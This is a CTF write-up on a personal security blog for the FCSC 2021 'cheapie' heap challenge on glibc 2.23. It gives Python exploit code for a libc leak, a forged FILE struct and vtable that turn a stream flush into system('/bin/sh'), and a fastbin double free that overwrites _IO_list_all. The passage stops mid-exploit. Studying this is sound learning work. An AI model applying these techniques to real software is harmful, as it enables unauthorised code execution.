+⠀⠀⠀⢠⡿⠁⠀⠀⠀⠀⠀⠉⠉⠁⠀⠀⠀⠀⠀⠀⠀⠀⠀⠈⠉⠉⠉⠉⡏⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⣾⡇⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⢧⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⣿⠀⠀⠀⠀⠀⠀⣠⣴⣦⣤⣀⠀⠀⠀⠀⠀⢀⡀⢀⡀⠀⠀⠀⠀⡟⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⣿⣾⠀⠀⠀⢀⢀⡿⠟⠀⠹⣿⣇⠀⠀⠀⣰⠁⠀⠀⠀⠀⠀⠀⣸⠁⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠘⣿⡣⡀⠀⠘⠀⡽⠀⠀⢀⣿⡟⠀⠀⠀⠳⡀⠀⠀⠀⠀⠀⡰⠃⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠈⠻⣮⣍⡀⠉⠀⢀⣠⡾⠟⠀⠀⠀⠀⠀⠁⠢⠤⠤⠔⠊⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⠀⠪⣍⣉⠉⠉⣡⡀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⠀⢤⣱⠙⢷⡒⠀⠋⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⢻⣦⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⠀⣠⣴⡶⠄⠀⢿⣇⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⠰⣿⡇⠀⠀⠀⣾⡏⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⠀⠙⠿⠦⠤⢞⠋⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⠀⠀⠀⡠⠔⠁⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⠀⠀⡜⠁⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⠀⠘⡃⠀⠀⣤⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⠀⠀⠱⢄⣀⡸⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+
+</pre>
+</div>
+    <div class="corner-art corner-art-bl" aria-hidden="true">
+<pre class="ascii-corner-art">
+⠀⠀⠀⠀⠀⠀⠀⠀⣠⠴⠶⣄⡢⡀⠀⠀⠀⠀⠀⠀⢀⣤⣶⣶⣤⡀⠀⢀⡴⣊⣭⣽⣦⣤⣄⡀⠠⣄⠀⠀⠀⠀⢠⣴⣶⣶⣄⠀⣀⢔⣒⣓⣐⠒⠂⢄⡠⡀⠀⠀⠀⠀⢀⣀⡀
+⠀⠀⠀⠀⠀⠀⠀⠸⢯⠀⠀⠈⢿⣎⠳⣄⠀⠀⠀⠀⠘⠿⠗⠘⣿⣿⢤⣫⣾⠟⠉⠀⠈⠉⠻⣿⣦⡈⢧⡀⠀⠀⠀⠉⢉⣿⣿⠀⢰⠟⠉⣽⣿⠇⠀⠀⠈⢮⠰⢄⡀⠀⠈⠁⡿
+⠀⠀⠀⠀⠀⠀⠀⠀⠀⡔⡄⠀⠘⣿⡄⠈⠳⢤⣀⠀⠀⠀⣠⣾⣿⠏⣢⢿⠗⠋⠐⢦⢰⣿⣆⣼⣿⠇⠣⡙⠶⢤⣤⣤⣾⠟⠁⠀⠀⠀⠀⠀⠀⠀⡤⠄⠀⢸⠀⠀⠈⠑⠒⠉⠀
+⠀⠀⠀⠀⠀⠀⠀⠀⠀⢣⢻⡄⠀⣿⡇⠐⡄⠀⠈⠉⠛⠛⣛⣉⡀⠀⠀⠀⠀⠘⠧⠊⠀⠉⠉⠉⠁⠀⠀⠑⢄⠀⠀⠀⠛⢙⡆⠀⠀⠀⠀⠀⠀⠀⠑⠤⠔⠋⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⣀⡀⠀⠀⢸⠘⣷⠀⣿⡇⠀⠈⠢⡀⠀⠀⠀⠉⠀⣹⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠑⠢⠤⠔⠋⠁⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⢾⠁⠚⠀⢀⡎⠀⣿⡄⣿⡅⠀⠀⠐⢌⠐⠠⠤⠤⠚⠁⠀⠀⠀⣀⣠⣤⣤⣀⡀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⣀⣀⣈⡒⠤⠔⠊⠀⠀⣿⢀⣿⡇⡄⠀⠀⠀⠑⢄⠀⠀⠀⠀⠀⢠⣾⡿⠟⠛⠛⠿⣿⣷⣄⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⣠⣾⠟⠛⢿⣿⡆⠀⠀⠀⢰⡟⢨⣿⢰⠀⠀⠀⠀⠀⠀⠱⡀⠀⠀⠀⣾⣿⡁⠀⠀⠀⠀⠈⢻⣿⣧⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⣿⣿⠀⠀⠘⠛⠁⠀⠀⢠⡿⠁⠈⣿⣷⡀⠀⠀⠀⠀⢀⣀⣈⢆⠀⠀⠈⠻⠷⠶⠄⠀⠀⠀⠀⣿⣿⣇⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠘⣿⣦⡀⠀⠀⠀⣀⡴⠟⢠⡄⠀⢿⣟⣇⠀⠀⠀⠀⠻⠇⠈⣧⠳⡀⠀⠀⠀⠀⠀⠀⠀⣀⡤⢼⣿⣿⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠈⠙⠛⠓⠒⠋⠉⠀⠀⡼⠀⠱⡘⢿⡜⢦⠀⠀⠀⠀⠀⢀⡿⠀⠱⡀⠀⠀⠀⠀⢠⠞⠁⠀⣼⣿⡿⣄⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⠀⠀⣠⠞⠁⠀⠀⠹⡌⢻⣆⠙⠢⠄⡤⠴⠋⠁⠀⠀⠹⡄⠀⠀⠀⣾⠀⠀⣰⣿⢿⡗⣸⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⣠⡾⠋⠀⡤⠤⡄⠀⢹⠀⠙⠷⣤⡀⠀⠀⠀⠀⠀⠀⠀⢳⠀⠀⠀⠸⣠⣼⡿⠋⠀⠉⠁⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⢠⡾⠋⠀⠀⠘⣇⠀⠁⣠⠟⠀⠀⠀⠈⠙⠳⢦⣄⣀⣀⠀⠀⣈⣆⣤⡴⣾⠟⠁⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⢠⡿⠁⠀⠀⠀⠀⠀⠉⠉⠁⠀⠀⠀⠀⠀⠀⠀⠀⠀⠈⠉⠉⠉⠉⡏⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⣾⡇⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⢧⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⣿⠀⠀⠀⠀⠀⠀⣠⣴⣦⣤⣀⠀⠀⠀⠀⠀⢀⡀⢀⡀⠀⠀⠀⠀⡟⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⣿⣾⠀⠀⠀⢀⢀⡿⠟⠀⠹⣿⣇⠀⠀⠀⣰⠁⠀⠀⠀⠀⠀⠀⣸⠁⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠘⣿⡣⡀⠀⠘⠀⡽⠀⠀⢀⣿⡟⠀⠀⠀⠳⡀⠀⠀⠀⠀⠀⡰⠃⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠈⠻⣮⣍⡀⠉⠀⢀⣠⡾⠟⠀⠀⠀⠀⠀⠁⠢⠤⠤⠔⠊⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⠀⠪⣍⣉⠉⠉⣡⡀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⠀⢤⣱⠙⢷⡒⠀⠋⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⢻⣦⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⠀⣠⣴⡶⠄⠀⢿⣇⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⠰⣿⡇⠀⠀⠀⣾⡏⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⠀⠙⠿⠦⠤⢞⠋⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⠀⠀⠀⡠⠔⠁⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⠀⠀⡜⠁⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⠀⠘⡃⠀⠀⣤⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⠀⠀⠱⢄⣀⡸⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+
+</pre>
+</div>
+    <div class="page-frame">
+                    <div class="site-shell" id="site-shell">
+
+        <header class="masthead">
+            <div class="masthead-inner">
+                <div class="masthead-top">
+                    <div>
+                        <div class="site-banner">=:[ ACHILLAMAN.GITHUB.IO ]:=</div>
+                        <div class="site-subbanner">PWN / REVERSE ENGINEERING / RESEARCH / NOTES</div>
+                    </div>
+                    <div class="masthead-controls">
+                        <button class="icon-btn" id="sidebar-toggle" aria-label="Toggle navigation" aria-expanded="true" type="button">[ NAV ]</button>
+                        <label class="theme-picker" for="theme-select">
+                            <span class="theme-picker-label">THEME</span>
+                            <select class="theme-select" id="theme-select" aria-label="Theme">
+                                <option value="night">NIGHT</option>
+                                <option value="dark">DARK</option>
+                                <option value="white">WHITE</option>
+                            </select>
+                        </label>
+                    </div>
+                </div>
+                <div class="masthead-rule">--------------------------------------------------------------------------------</div>
+            </div>
+        </header>
+
+        <div class="layout">
+<aside class="sidebar" id="sidebar" aria-label="Site navigation">
+                <div class="sidebar-block">
+                    <div class="sidebar-title">.:: NAVIGATION ::.</div>
+                    <nav class="site-nav" aria-label="Primary">
+                        <ul class="nav-list">
+                            
+                            
+                            <li class="nav-group">
+                                <a href="/" class="nav-link nav-link-primary ">[1] Introduction</a>
+                                
+                                <ul class="nav-sublist">
+                                    
+                                    <li class="nav-item">
+                                        <a href="/" class="nav-link ">+ Whoami</a>
+                                        
+                                    </li>
+                                    
+                                </ul>
+                                
+                            </li>
+                            
+                            
+                            
+                            <li class="nav-group">
+                                <a href="/writeups/" class="nav-link nav-link-primary ">[2] Writeups & Archive</a>
+                                
+                                <ul class="nav-sublist">
+                                    
+                                    <li class="nav-item">
+                                        <a href="/writeups/" class="nav-link ">+ Notable CTF Writeups</a>
+                                        
+                                    </li>
+                                    
+                                    <li class="nav-item">
+                                        <a href="/archive/" class="nav-link ">+ Full CTF Archive</a>
+                                        
+                                    </li>
+                                    
+                                    <li class="nav-item">
+                                        <a href="/research/" class="nav-link ">+ Research</a>
+                                        
+                                    </li>
+                                    
+                                </ul>
+                                
+                            </li>
+                            
+                            
+                            
+                            
+                        </ul>
+                    </nav>
+                </div>
+
+<div class="sidebar-block">
+                    <div class="sidebar-title">.:: CONTACT ::.</div>
+                    <div class="sidebar-text">
+                        <div>github: <a class="sidebar-foot-link" href="https://github.com/AchillaMan" target="_blank" rel="noopener noreferrer">AchillaMan</a></div>
+                        <div>discord: achillaman</div>
+                    </div>
+                </div>
+            </aside>
+
+            <main class="page-content">
+                <div class="page-inner">
+                    
+                    <header class="post-header">
+                        <div class="phrack-bar">-----------------------------------------------------------------------------</div>
+                        <div class="post-kicker">
+                            <span>Category: pwn - medium</span>
+                            <span>Date: 2026-07-19</span>
+                        </div>
+                        <h1 class="post-title">FCSC 2021 - cheapie</h1>
+                        
+                        <div class="tags post-tags">
+                            <span class="tag">[x86-64]</span><span class="tag">[heap]</span><span class="tag">[fsop]</span><span class="tag">[glibc-2.23]</span>
+                        </div>
+                        
+                        <div class="phrack-bar">-----------------------------------------------------------------------------</div>
+                    </header>
+                    
+
+                    <article class="prose">
+                        <h2 id="fcsc-2021---pwn---cheapie---medium">FCSC 2021 - pwn - cheapie - medium</h2>
+
+<p>this is another heap challenge which runs on glibc-2.23, we are allowed to malloc chunks, free them and read their contents</p>
+
+<p>we initially leak a libc pointer via reading an allocating a chunk large enough that when freed lands in the unsorted bin, and when we read its bk/fd pointer to get a leak of the main_arena address (libc address) to then calculate the libc base:</p>
+<div class="language-python highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="n">chunk0</span> <span class="o">=</span> <span class="nf">malloc</span><span class="p">(</span><span class="mh">0x100</span><span class="p">,</span> <span class="sa">b</span><span class="sh">"</span><span class="s">AAAA</span><span class="sh">"</span><span class="p">)</span>
+<span class="n">chunk1</span> <span class="o">=</span> <span class="nf">malloc</span><span class="p">(</span><span class="mh">0x100</span><span class="p">,</span> <span class="sa">b</span><span class="sh">"</span><span class="s">BBBB</span><span class="sh">"</span><span class="p">)</span>
+<span class="nf">free</span><span class="p">(</span><span class="n">chunk0</span><span class="p">)</span>
+
+<span class="n">chunk0_data</span> <span class="o">=</span> <span class="nf">read</span><span class="p">(</span><span class="n">chunk0</span><span class="p">)</span>
+<span class="n">main_arena_leak</span> <span class="o">=</span> <span class="nf">u64</span><span class="p">(</span><span class="n">chunk0_data</span><span class="p">[:</span><span class="mi">8</span><span class="p">])</span>
+<span class="n">libc</span><span class="p">.</span><span class="n">address</span> <span class="o">=</span> <span class="n">main_arena_leak</span> <span class="o">-</span> <span class="mi">88</span> <span class="o">-</span> <span class="p">(</span><span class="n">libc</span><span class="p">.</span><span class="n">sym</span><span class="p">.</span><span class="n">__malloc_hook</span> <span class="o">+</span> <span class="mh">0x10</span><span class="p">)</span>
+</code></pre></div></div>
+
+<p>we then forge a fake vtable and file struct</p>
+
+<p>the <code class="language-plaintext highlighter-rouge">_IO_jump_t</code> vtable layout on x86-64 places __overflow at offset 0x18
+writing system’s address there means any code path that calls fp-&gt;vtable-&gt;__overflow(fp, …) will actually execute system(fp)</p>
+<div class="language-python highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="n">dummy_vtable</span> <span class="o">=</span> <span class="nf">flat</span><span class="p">([</span>
+    <span class="nf">p64</span><span class="p">(</span><span class="mi">0</span><span class="p">)</span> <span class="o">*</span> <span class="mi">3</span><span class="p">,</span> <span class="c1"># 0x00 
+</span>    <span class="nf">p64</span><span class="p">(</span><span class="n">libc</span><span class="p">.</span><span class="n">sym</span><span class="p">.</span><span class="n">system</span><span class="p">)</span>
+<span class="p">])</span>
+<span class="n">dummy_vtable_addr</span> <span class="o">=</span> <span class="nf">malloc</span><span class="p">(</span><span class="mh">0x100</span><span class="p">,</span> <span class="n">dummy_vtable</span><span class="p">)</span>
+<span class="n">log</span><span class="p">.</span><span class="nf">success</span><span class="p">(</span><span class="sa">f</span><span class="sh">"</span><span class="s">dummy_vtable_addr: </span><span class="si">{</span><span class="nf">hex</span><span class="p">(</span><span class="n">dummy_vtable_addr</span><span class="p">)</span><span class="si">}</span><span class="sh">"</span><span class="p">)</span>
+</code></pre></div></div>
+
+<p>this is a forged <code class="language-plaintext highlighter-rouge">_IO_FILE_plus</code>. the three fields that matter for triggering a flush in <code class="language-plaintext highlighter-rouge">_IO_flush_all_lockp()</code></p>
+<ol>
+  <li><code class="language-plaintext highlighter-rouge">_IO_write_ptr &gt; _IO_write_base</code>: tells glibc this stream has unflushed buffered output</li>
+  <li><code class="language-plaintext highlighter-rouge">_mode &lt;= 0 (offset 0xc0</code>): marks the stream as byte-oriented (not wide-oriented), which is required for the flush path we are targeting</li>
+  <li><code class="language-plaintext highlighter-rouge">vtable at offset 0xd8 (standard for _IO_FILE_plus on x86-64)</code>: points at our fake vtable</li>
+</ol>
+
+<p>we set the first 8 bytes of the fake file struct (_flags) to be <code class="language-plaintext highlighter-rouge">'/bin/sh\x00'</code> so when the flush logic triggers <code class="language-plaintext highlighter-rouge">__overflow(fp, EOF)</code>, fp which is the address of this fake FILE strut is passed in rdi. Since <code class="language-plaintext highlighter-rouge">__overflow</code> has been redirected to system, this is system(fp). <code class="language-plaintext highlighter-rouge">system()</code> interprets its argument as a char*, and the bytes stored at that address happen to spell <code class="language-plaintext highlighter-rouge">"/bin/sh\0"</code>  so the net effect is <code class="language-plaintext highlighter-rouge">system("/bin/sh")</code></p>
+
+<div class="language-python highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="n">dummy_file</span> <span class="o">=</span> <span class="nf">flat</span><span class="p">([</span>
+    <span class="sa">b</span><span class="sh">'</span><span class="s">/bin/sh</span><span class="se">\x00</span><span class="sh">'</span><span class="p">,</span>         <span class="c1"># 0x00 _flags
+</span>    <span class="nf">p64</span><span class="p">(</span><span class="mh">0x61</span><span class="p">),</span>              <span class="c1"># 0x08 _IO_read_ptr 
+</span>    <span class="nf">p64</span><span class="p">(</span><span class="mi">0</span><span class="p">)</span> <span class="o">*</span> <span class="mi">2</span><span class="p">,</span>             <span class="c1"># 0x10 - 0x18
+</span>    <span class="nf">p64</span><span class="p">(</span><span class="mi">1</span><span class="p">),</span>                 <span class="c1"># 0x20 _IO_write_base
+</span>    <span class="nf">p64</span><span class="p">(</span><span class="mi">2</span><span class="p">),</span>                 <span class="c1"># 0x28 _IO_write_ptr (must be &gt; write_base to trigger flush)
+</span>    <span class="nf">p64</span><span class="p">(</span><span class="mi">0</span><span class="p">)</span> <span class="o">*</span> <span class="mi">18</span><span class="p">,</span>            <span class="c1"># padding to reach 0xc0
+</span>    <span class="nf">p32</span><span class="p">(</span><span class="mi">0</span><span class="p">),</span>                 <span class="c1"># 0xc0 _mode (must be &lt;= 0)
+</span>    <span class="nf">p8</span><span class="p">(</span><span class="mi">0</span><span class="p">)</span> <span class="o">*</span> <span class="mi">20</span><span class="p">,</span>             <span class="c1"># padding to reach 0xd8
+</span>    <span class="nf">p64</span><span class="p">(</span><span class="n">dummy_vtable_addr</span><span class="p">),</span> <span class="c1"># 0xd8 vtable
+</span><span class="p">])</span>
+
+</code></pre></div></div>
+
+<p>we then after trigger a fastbin double free to get an arbitrary write (we are not allowed to free the same chunk 2 times in a row, however the following bypass works):</p>
+<div class="language-python highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="n">chunk2</span> <span class="o">=</span> <span class="nf">malloc</span><span class="p">(</span><span class="mh">0x68</span><span class="p">,</span> <span class="sa">b</span><span class="sh">"</span><span class="s">CCCC</span><span class="sh">"</span><span class="p">)</span>
+<span class="n">chunk3</span> <span class="o">=</span> <span class="nf">malloc</span><span class="p">(</span><span class="mh">0x68</span><span class="p">,</span> <span class="sa">b</span><span class="sh">"</span><span class="s">DDDD</span><span class="sh">"</span><span class="p">)</span>
+<span class="nf">free</span><span class="p">(</span><span class="n">chunk2</span><span class="p">)</span>
+<span class="nf">free</span><span class="p">(</span><span class="n">chunk3</span><span class="p">)</span>
+<span class="nf">free</span><span class="p">(</span><span class="n">chunk2</span><span class="p">)</span>
+</code></pre></div></div>
+<p>which results in: <code class="language-plaintext highlighter-rouge">fastbin_head -&gt; chunk2 -&gt; chunk3 -&gt; chunk2 -&gt; chunk3 -&gt; ... (chunk2-&gt;fd = chunk3, chunk3-&gt;fd = chunk2)</code></p>
+
+<p>we then allocate 4 chunks:</p>
+
+<ol>
+  <li>returns chunk2 (current head). Writes <code class="language-plaintext highlighter-rouge">_IO_list_all - 35</code> this becomes chunk2’s new fd value once it’s back in a freed state, poisoning what the next pop from this slot will see as the next free chunk</li>
+  <li>returns chunk3 (head advances there). content is just filler, the important thing is this pop happens.</li>
+  <li>returns chunk2 again (the cycle brings it back around). the freelist’s next pointer is now read from chunk2’s current in-memory content which is the poisoned value written in step 1: _IO_list_all - 35. The allocator now believes there’s a legitimate free fastbin chunk sitting at that address.</li>
+  <li>returns a chunk at _IO_list_all - 35. Its usable data area starts 0x10 bytes past the chunk start (at (_IO_list_all - 35) + 16 = _IO_list_all - 19). The payload writes 35 - 16 = 19 zero-padding bytes to walk forward exactly to _IO_list_all, followed by p64(dummy_file_addr), the result is that _IO_list_all now points to our fake file struct</li>
+</ol>
+
+<div class="language-python highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nf">malloc</span><span class="p">(</span><span class="mh">0x68</span><span class="p">,</span> <span class="nf">p64</span><span class="p">(</span><span class="n">libc</span><span class="p">.</span><span class="n">sym</span><span class="p">.</span><span class="n">_IO_list_all</span> <span class="o">-</span> <span class="mi">35</span><span class="p">))</span>
